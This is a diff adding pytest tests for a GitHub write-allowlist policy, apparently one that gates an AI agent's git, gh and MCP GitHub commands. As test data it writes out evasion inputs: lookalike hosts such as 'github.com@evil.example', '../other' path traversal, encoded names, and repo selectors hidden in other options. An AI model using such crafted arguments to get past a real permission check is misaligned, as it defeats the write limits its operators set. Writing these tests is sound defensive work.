     assert validate_factory_params(_HANDLER, {"read_all": "yes"}) is not None
+
+
+# ══════════════════════════════════════════════════════════════════════════════
+# Write targets — repository authority comes from the command's target operand
+# ══════════════════════════════════════════════════════════════════════════════
+
+
+def _target_action(
+    command: str, *, restrict_branches: bool = True, allow_destructive: bool = False
+) -> str:
+    """Return the decision for *command* under an ``example/allowed`` write allowlist."""
+    policy = github_policy(
+        write_repos=["example/allowed"],
+        write_branches=["main"] if restrict_branches else None,
+        allow_destructive=allow_destructive,
+    )
+    return _action(policy(_sh(command)))
+
+
+@pytest.mark.parametrize(
+    "url",
+    [
+        "https://elsewhere.example/github.com/example/allowed",
+        "https://github.com.elsewhere.example/example/allowed",
+        "https://lookalike-github.com/example/allowed",
+        "https://example.com/?next=https://github.com/example/allowed",
+    ],
+)
+def test_repository_url_with_foreign_host_is_not_github(url: str) -> None:
+    """Only a URL whose host is exactly ``github.com`` yields a repository."""
+    assert _normalize_repo(url) == ""
+    assert _target_action(f"git push {url} main") == "ASK"
+
+
+def test_repository_url_is_normalized_for_github_host() -> None:
+    assert _normalize_repo("https://github.com/Example/Allowed/pull/1") == "example/allowed"
+    assert _normalize_repo("git@github.com:Example/Allowed.git") == "example/allowed"
+
+
+@pytest.mark.parametrize(
+    "reference",
+    [
+        "github.com/Example/Allowed",
+        "github.com/Example/Allowed.git",
+        "github.com:Example/Allowed",
+        "https://github.com/Example/Allowed",
+    ],
+)
+def test_scheme_less_github_reference_is_normalized(reference: str) -> None:
+    assert _normalize_repo(reference) == "example/allowed"
+
+
+@pytest.mark.parametrize(
+    "reference",
+    [
+        "notgithub.com/example/allowed",
+        "github.com.example/example/allowed",
+        "github.com@evil.example/example/allowed",
+        "github.com/example/%61llowed",
+        "github.com/example/allowed/../other",
+    ],
+)
+def test_scheme_less_reference_with_foreign_host_or_unsafe_path_is_rejected(
+    reference: str,
+) -> None:
+    assert _normalize_repo(reference) == ""
+
+
+def test_scheme_less_allowlist_entries_and_repo_arguments_are_honored() -> None:
+    policy = github_policy(write_repos=["github.com/example/allowed"])
+    assert _target_action("gh pr create -R github.com/example/allowed --base main") == "ALLOW"
+    assert _target_action("gh pr create -R github.com/example/other --base main") == "DENY"
+    colon_policy = github_policy(write_repos=["github.com:example/allowed"])
+    assert _action(colon_policy(_sh("gh pr create -R example/allowed --base main"))) == "ALLOW"
+    mcp_result = policy(
+        tc("mcp__github__create_issue", {"repository": "github.com/example/other"})
+    )
+    assert mcp_result is not None and mcp_result["result"] == "DENY"
+    assert (
+        policy(tc("mcp__github__create_issue", {"repository": "github.com/example/allowed"}))
+        is None
+    )
+
+
+def test_unparseable_allowlist_entry_is_dropped_with_warning(
+    caplog: pytest.LogCaptureFixture,
+) -> None:
+    with caplog.at_level("WARNING", logger="omnigent.policies.builtins.github"):
+        policy = github_policy(
+            write_repos=["example/allowed", "https://github.com/example/allowed/../other"]
+        )
+    assert "https://github.com/example/allowed/../other" in caplog.text
+    assert _action(policy(_sh("gh pr create -R example/allowed --base main"))) == "ALLOW"
+    assert _action(policy(_sh("gh pr create -R example/other --base main"))) == "DENY"
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "git push https://github.com/example/allowed/../other main",
+        "git push https://github.com/example/allowed/extra main",
+        "git push https://github.com/example/allowed/pull/1 main",
+        "gh pr merge https://github.com/example/allowed/../other/pull/1",
+    ],
+)
+def test_repository_url_with_extra_path_segments_is_not_trusted(command: str) -> None:
+    assert _target_action(command) == "ASK"
+
+
+def test_gh_write_uses_only_an_explicit_target() -> None:
+    assert (
+        _target_action("gh pr create --body https://github.com/example/allowed --base main")
+        == "ASK"
+    )
+    assert (
+        _target_action("gh pr create -R example/other --body https://github.com/example/allowed")
+        == "DENY"
+    )
+    assert _target_action("gh pr create -R example/allowed --base main") == "ALLOW"
+    assert _target_action("gh -R example/allowed pr create --base main") == "ALLOW"
+    assert _target_action("gh -R example/other pr create --base main") == "DENY"
+    assert _target_action("gh --unknown-global pr create -R example/allowed") == "ASK"
+    assert _target_action("gh pr merge https://github.com/example/allowed/pull/1") == "ALLOW"
+    assert _target_action("gh repo create example/allowed") == "ALLOW"
+    # A selector written as the value of another option does not select a repo.
+    for consumed in ("--title -Rexample/allowed", "--title --repo=example/allowed"):
+        assert _target_action(f"gh issue create {consumed} --body example") == "ASK"
+    assert _target_action("gh pr create --base -Rexample/allowed") == "ASK"
+    assert _target_action("gh pr create -R example/allowed -dRexample/other") == "ASK"
+    # After a flag that takes no value, the selector is a selector.
+    assert _target_action("gh pr create --draft -R example/allowed --base main") == "ALLOW"
+    assert _target_action("gh pr create --draft -R example/other --base main") == "DENY"
+
+
+@pytest.mark.parametrize(
+    "command,expected",
+    [
+        (
+            "gh api -X POST repos/example/other/issues -f body=https://github.com/example/allowed",
+            "DENY",
+        ),
+        (
+            "gh api -X POST repos/example/allowed/issues -f body=https://github.com/example/other",
+            "ALLOW",
+        ),
+        ("gh api -f body=repos/example/allowed/issues -X POST repos/example/other/issues", "DENY"),
+        (
+            "gh api -H X-Trace:repos/example/allowed/issues -X POST repos/example/other/issues",
+            "DENY",
+        ),
+        ("gh api --unknown-flag repos/example/allowed/issues -X POST", "ASK"),
+        ("gh api -X POST -- repos/example/allowed/issues", "ALLOW"),
+        ("gh api -X FOO repos/example/other/issues", "ASK"),
+        ("gh api --method=POST repos/example/other/issues", "DENY"),
+        ("gh api https://api.github.com/repos/example/allowed/issues -X POST", "ALLOW"),
+        ("gh api -X POST https://elsewhere.example/repos/example/allowed/issues", "ASK"),
+        (
+            "gh api -R example/allowed -X POST https://elsewhere.example/repos/example/allowed/issues",
+            "ASK",
+        ),
+        ("gh api -R example/allowed graphql -X POST", "ASK"),
+        ("gh api repos/example/other/issues -XGET -XPOST", "DENY"),
+        ("gh api repos/example/other/issues --input=body.json", "DENY"),
+        ("gh api -X POST repos/example/allowed/../other/issues", "ASK"),
+        ("gh api -X POST repos/example/allowed/issues --hostname other.example", "ASK"),
+        # --cache and --preview take values, so the endpoint is the next operand.
+        ("gh api --cache 1h repos/example/other/issues -X POST", "DENY"),
+        ("gh api -p example-preview --cache 1h repos/example/allowed/issues -X POST", "ALLOW"),
+        ("gh api --cache 1h repos/example/allowed/issues -f title=x", "ALLOW"),
+        # An explicit read method overrides the POST implied by field flags.
+        ("gh api -X GET repos/example/other/issues -f q=x", "ALLOW"),
+        ("gh api -F q=x -X HEAD repos/example/other/issues", "ALLOW"),
+        ("gh api -X GET -X POST repos/example/other/issues -f q=x", "DENY"),
+        ("gh api -X POST -X GET repos/example/other/issues", "DENY"),
+        # A token an option takes as its value is never read as a method.
+        ("gh api repos/example/other/issues --input -XGET", "DENY"),
+        ("gh api repos/example/other/issues -H -XGET -f title=x", "DENY"),
+        ("gh api --input -XGET repos/example/allowed/issues", "ALLOW"),
+        # A method at the end of a short cluster still counts.
+        ("gh api -iX POST repos/example/other/issues", "DENY"),
+        ("gh api repos/example/other/issues --input", "ASK"),
+    ],
+)
+def test_gh_api_repository_comes_from_the_endpoint(command: str, expected: str) -> None:
+    assert _target_action(command) == expected
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "gh pr create -R example/allowed -R example/other --base main",
+        "gh -R example/allowed pr create -R example/other --base main",
+        "gh pr create -R example/allowed -Rexample/other --base main",
+        "gh pr create -R example/allowed --base main --base release",
+        (
+            "gh api -X POST repos/example/allowed/issues"
+            " --hostname github.com --hostname other.example"
+        ),
+    ],
+)
+def test_conflicting_gh_selectors_require_approval(command: str) -> None:
+    assert _target_action(command) == "ASK"
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "gh pr merge https://github.com/example/other/pull/1 -R example/allowed",
+        "gh pr merge -R example/allowed https://github.com/example/other/pull/1",
+        "gh issue close https://github.com/example/other/issues/1 --repo example/allowed",
+    ],
+)
+def test_gh_url_argument_naming_another_repo_than_explicit_repo_asks(command: str) -> None:
+    assert _target_action(command) == "ASK"
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "gh pr merge https://github.com/example/allowed/pull/1 -R example/allowed",
+        "gh pr merge -R example/allowed https://github.com/example/allowed/pull/1",
+    ],
+)
+def test_gh_url_argument_naming_explicit_repo_is_accepted(command: str) -> None:
+    assert _target_action(command) == "ALLOW"
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "gh pr create -R example/allowed -R Example/Allowed --base main",
+        "gh -R example/allowed pr create -R example/allowed --base main",
+        "gh pr create -R example/allowed --base main --base main",
+        "gh api -X POST repos/example/allowed/issues --hostname github.com --hostname GitHub.com",
+    ],
+)
+def test_repeated_identical_gh_selectors_are_accepted(command: str) -> None:
+    assert _target_action(command) == "ALLOW"
+
+
+def test_gh_api_delete_is_destructive() -> None:
+    command = "gh api -X DELETE repos/example/allowed/issues/1"
+    assert _target_action(command) == "DENY"
+    assert _target_action(command, allow_destructive=True) == "ALLOW"
